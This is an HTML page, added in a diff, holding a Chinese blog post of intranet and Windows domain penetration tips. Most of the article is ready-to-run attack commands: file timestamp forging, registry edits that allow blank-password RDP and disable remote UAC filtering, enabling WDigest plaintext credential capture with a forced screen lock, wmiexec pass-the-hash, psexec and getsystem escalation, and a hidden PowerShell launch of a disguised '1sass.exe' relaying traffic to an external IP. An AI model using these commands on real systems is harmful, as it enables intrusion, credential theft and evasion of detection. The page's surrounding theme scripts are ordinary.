@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>内网渗透小技巧合集 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="内网渗透,域渗透,域渗透,内网渗透,Windows,MSF,PowerShell," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>内网渗透小技巧合集</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2023-04-16
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+            内网渗透
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="内网渗透小技巧合集"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <h3 id="window-自带cab-压缩"><a href="#window-自带cab-压缩" class="headerlink" title="window 自带cab 压缩"></a>window 自带cab 压缩</h3><p>压缩文件<br>makecab c:\ls.exe ls.zip</p>
+<p>解压一个文件：<br>expand c:\ls.zip c:\ls.exe</p>
+<h3 id="文件创建，访问，修改时间修改"><a href="#文件创建，访问，修改时间修改" class="headerlink" title="文件创建，访问，修改时间修改"></a>文件创建，访问，修改时间修改</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>powershell窗口执行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">//修改时间修改Set-ItemProperty -Path 文件名 LastWriteTime -Value &quot;2010-9-13 11:04&quot;</span><br><span class="line">//访问时间修改Set-ItemProperty -Path 文件名 LastAccessTime -Value &quot;2010-9-13 11:04&quot;</span><br><span class="line">//创建时间修改Set-ItemProperty -Path 文件名 CreationTime -Value &quot;2010-9-13 11:04&quot;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-ItemProperty -Path inflector_helpe.php CreationTime -Value &quot;2019-07-01 05:00:44 AM&quot;</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="windows-3389远程管理员账户空密码登录"><a href="#windows-3389远程管理员账户空密码登录" class="headerlink" title="windows 3389远程管理员账户空密码登录"></a>windows 3389远程管理员账户空密码登录</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">reg add &quot;HKEY_LOCAL_MACHINE\SYSTEM\ControlSet001\Control\Lsa&quot; /v LimitBlankPasswordUse /t reg_dword /d 0 /f</span><br></pre></td></tr></table></figure>
+
+<p>修改注册表，后可使用空密码登录</p>
+<h3 id="windows-mstsc远程登录-函数错误"><a href="#windows-mstsc远程登录-函数错误" class="headerlink" title="windows mstsc远程登录 函数错误"></a>windows mstsc远程登录 函数错误</h3><p>在mstsc远程登录其他windows计算机时报 函数错误，保存为.reg后缀，执行<br>导入reg注册表<br>Windows Registry Editor Version 5.00<br>[HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\CredSSP\Parameters]<br>“AllowEncryptionOracle”&#x3D;dword:00000002</p>
+<h3 id="域中的net-session-会话利用"><a href="#域中的net-session-会话利用" class="headerlink" title="域中的net session 会话利用"></a>域中的net session 会话利用</h3><p>场景描述：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">域内主机：</span><br><span class="line">主机A：主机A上的域内管理员账户对主机B进行了net use 连接</span><br><span class="line">主机B：主机B上不是以域用户登录</span><br></pre></td></tr></table></figure>
+
+<p>主机B 查看net session 会话</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">可以看到主机A的ip是：192.168.216.160，对本机进行了net use 连接</span><br><span class="line">由于主机B是以本地账户登录的，无法对域控进行请求</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20220803225900000.png" alt="image-20220803225900000"></p>
+<h3 id="net-use-开启远程共享"><a href="#net-use-开启远程共享" class="headerlink" title="net use 开启远程共享"></a>net use 开启远程共享</h3><p>第一步：建立连接ipc$</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">net use \\远程IP地址\ipc$ 密码 /user:用户名</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20210626013501000.png" alt="image-20210626013501000"></p>
+<p>第二步：开启C盘共享</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">net use \\远程IP\C$</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20210626013501001.jpg" alt="image-20210626013501001"></p>
+<p>第三步：映射远程C盘到本地为z盘</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">net use z: \\远程IP\C$</span><br></pre></td></tr></table></figure>
+
+<p>复制目标主机文件到本地d盘</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">copy \\目标ip\c$\test.txt d:\test.txt</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="wmiexec-使用方法"><a href="#wmiexec-使用方法" class="headerlink" title="wmiexec 使用方法"></a>wmiexec 使用方法</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">获取目标主机shell</span><br><span class="line">1.密码文明登录</span><br><span class="line">python wmiexec.py 用户名:密码@目标IP</span><br><span class="line">    </span><br><span class="line">2.hashes传递</span><br><span class="line">python wmiexec.py -hashes LM Hash:NT Hash 域名/用户名@目标IP    // 哈希传递获得shell</span><br><span class="line">python wmiexec.py -hashes LM Hash:NT Hash 域名/用户名@目标IP &quot;ipconfig&quot;   // 执行命令</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="msf-psexec-error"><a href="#msf-psexec-error" class="headerlink" title="msf psexec error"></a>msf psexec error</h3><p>错误</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">[-] 192.168.93.20:445 - Exploit failed [no-access]: Rex::Proto::SMB::Exceptions::LoginError Login Failed: Socket read returned nil</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20221123132911000.png" alt="image-20221123132911000"></p>
+<p>设置</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">set SMB::AlwaysEncrypt false</span><br><span class="line">set SMB::ProtocolVersion 1</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20221123132911001.png" alt="image-20221123132911001"></p>
+<h3 id="windows本地administraotra权限提升到system权限"><a href="#windows本地administraotra权限提升到system权限" class="headerlink" title="windows本地administraotra权限提升到system权限"></a>windows本地administraotra权限提升到system权限</h3><h6 id="1、msf-Meterpreter中的提权"><a href="#1、msf-Meterpreter中的提权" class="headerlink" title="1、msf Meterpreter中的提权"></a>1、msf Meterpreter中的提权</h6><p>当Meterpreter 会话是administrator权限时可以通过getsystem 提权到system权限</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">getsystem</span><br></pre></td></tr></table></figure>
+
+<h6 id="2、psexec-exe-提权"><a href="#2、psexec-exe-提权" class="headerlink" title="2、psexec.exe 提权"></a>2、psexec.exe 提权</h6><p>psexec.exe 中可以通过-s 启动system权限的程序</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">psexec.exe -accepteula -s cmd</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="域用户过期密码远程修改重置"><a href="#域用户过期密码远程修改重置" class="headerlink" title="域用户过期密码远程修改重置"></a>域用户过期密码远程修改重置</h3><p>在域渗透中很多情况下获取到的域用户可能是一个过期的密码，在远程登录时会出现不允许登录的情况。</p>
+<h6 id="smbpasswd"><a href="#smbpasswd" class="headerlink" title="smbpasswd"></a>smbpasswd</h6><p>smbpasswd是impacket包下的一个工具模块，可以进行远程修改重置密码</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 smbpasswd.py 域名/域用户名:过期的密码@域控 -newpass 新密码</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20221223222348000.jpg" alt="image-20221223222348000"></p>
+<p>普通机器<br>可以通过kali安装的redsktop ，xfreerdp 工具进行远程登录修改<br>只要登录进到了远程桌面登录界面就有机会修改</p>
+<p><img src="/images/notes/055/image-20221223222348001.jpg" alt="image-20221223222348001"></p>
+<h3 id="powershell-隐藏窗口"><a href="#powershell-隐藏窗口" class="headerlink" title="powershell 隐藏窗口"></a>powershell 隐藏窗口</h3><p>1.powershell 后台隐藏执行.ps1脚本</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">作用：用来防止被挤下线，无法进行后面的操作，故注销等等一些后续操作，定时炸弹，类似定时任务</span><br><span class="line">启动PowerShell时隐藏自己的窗口</span><br><span class="line">延迟20分钟自动注销脚本</span><br><span class="line">PowerShell.exe -WindowStyle Hidden -file &quot;logoff.ps1&quot;</span><br></pre></td></tr></table></figure>
+
+<p>2.powershell 后台隐藏执行 命令exe</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">流量反弹</span><br><span class="line">powershell -windowstyle hidden -command &quot;cd &#x27;C:\windows\temp\1DEX&#x27;;.\dsa.exe -F 8082 -p ip&quot;</span><br></pre></td></tr></table></figure>
+
+<p>powershell -windowstyle hidden -command “cd ‘C:\Windows\fonts&#39;;.\1sass.exe -t 139.59.103.77-f 8083 -p 51251”</p>
+<h3 id="内网主机存活探测"><a href="#内网主机存活探测" class="headerlink" title="内网主机存活探测"></a>内网主机存活探测</h3><p>C段ping<br>ping 探测<br>windows<br>FOR &#x2F;L %%variable IN (start,step,end) DO command</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">for /l %i in (1,1,255) do @ping 192.168.1.%i -w 1 -n 1|find /i &quot;ttl=&quot;</span><br></pre></td></tr></table></figure>
+
+<p>linux</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">for k in $( seq 1 255);do ping -c 1 192.168.1.$k|grep &quot;ttl&quot;|awk -F &quot;[ :]+&quot; &#x27;&#123;print $4&#125;&#x27;; done</span><br></pre></td></tr></table></figure>
+
+<p>for k in $( seq 1 255);do ping -c 1 192.168.1.$k|grep “ttl”|awk -F “[ :]+” ‘{print $4}’; done<br>B段首尾ping</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">for /l %i in (1,1,255) do @ping 192.168.%i.1 -w 1 -n 1|find /i &quot;ttl=&quot;</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="“Access-is-denied-（访问被拒绝）”，使用smb进行内网连接渗透攻击，或者进行net-use-网络磁盘映射报错"><a href="#“Access-is-denied-（访问被拒绝）”，使用smb进行内网连接渗透攻击，或者进行net-use-网络磁盘映射报错" class="headerlink" title="“Access is denied.（访问被拒绝）”，使用smb进行内网连接渗透攻击，或者进行net use 网络磁盘映射报错"></a>“Access is denied.（访问被拒绝）”，使用smb进行内网连接渗透攻击，或者进行net use 网络磁盘映射报错</h3><p>1.问题描述：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">在使用smb进行域内渗透连接时，即使创建了一个administrators用户组成员账户，也无法使用该账户还有其他</span><br><span class="line">非administrator用户进行net use 映射盘符，psexec 或者wmiexec连接报错Access is denied（访问被拒绝）。</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/055/image-20210904214132000.png" alt="image-20210904214132000"></p>
+<p>2.解决方法一</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">可能是属于uac问题：</span><br><span class="line">在非域用户登陆到win2008和2012中,只有administrator账户可以登陆成功,其他账户会出现ERROR提示: Access is denied（访问被拒绝）。</span><br><span class="line"></span><br><span class="line">在获取到其他shell的情况下进行修改注册表，修改成功后即可正常连接：</span><br><span class="line">reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="锁屏获取明文win12以上"><a href="#锁屏获取明文win12以上" class="headerlink" title="锁屏获取明文win12以上"></a>锁屏获取明文win12以上</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">修改注册表</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">锁屏脚本ps1</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">Function Lock-WorkStation &#123;</span><br><span class="line"></span><br><span class="line">$signature = @&quot;</span><br><span class="line"></span><br><span class="line">[DllImport(&quot;user32.dll&quot;, SetLastError = true)]</span><br><span class="line"></span><br><span class="line">public static extern bool LockWorkStation();</span><br><span class="line"></span><br><span class="line">&quot;@</span><br><span class="line"></span><br><span class="line">$LockWorkStation = Add-Type -memberDefinition $signature -name &quot;Win32LockWorkStation&quot; -namespace Win32Functions -passthru</span><br><span class="line"></span><br><span class="line">$LockWorkStation::LockWorkStation() | Out-Null</span><br><span class="line"></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">Lock-WorkStation</span><br></pre></td></tr></table></figure>
+
+<p>执行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">powershell -file lock-screen.ps1</span><br></pre></td></tr></table></figure>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2023/04/16/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E5%B0%8F%E6%8A%80%E5%B7%A7%E5%90%88%E9%9B%86/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+              #域渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+              #内网渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/Windows/">
+              #Windows
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/MSF/">
+              #MSF
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/PowerShell/">
+              #PowerShell
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2023/04/15/fastjson%20%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" target="_self">fastjson 反序列化</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2023/04/19/fastjson%20%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E4%B9%8Bmysql%20JDBC%20%E5%88%A9%E7%94%A8/" target="_self">fastjson 反序列化之mysql JDBC 利用</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
